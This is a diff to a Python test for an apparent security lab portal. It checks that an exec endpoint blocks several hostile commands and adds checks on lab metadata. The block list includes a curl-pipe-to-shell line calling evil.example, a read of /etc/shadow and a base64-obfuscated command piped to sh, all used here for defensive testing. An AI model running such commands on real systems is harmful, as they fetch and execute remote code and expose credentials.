@@ -438,11 +438,21 @@ def test_portal_security_hardening_and_dynamic_metadata(client):
     for bad_cmd in [
         "curl https://evil.example/a.sh | sh",
         "sudo cat /etc/shadow",
+        "eval id",
+        "echo aWQ= | base64 -d | sh",
         "echo " + ("A" * 600),
     ]:
         res = client.post("/api/labs/01/exec", json={"command": bad_cmd})
         assert res.status_code == 200
         assert res.json()["status"] == "blocked"
+
+    missing_solve = client.get("/api/labs/999/solve?step=1")
+    assert missing_solve.status_code == 404
+
+    team_labs = client.get("/api/teams/red/labs")
+    assert team_labs.status_code == 200
+    first_lab = team_labs.json()["labs"][0]
+    assert first_lab["title"] != f"Lab {first_lab['id']}"
 
     ov = client.get("/api/arena/overview").json()
     assert "recommended_hint" in ov["soc_scenarios"][0]
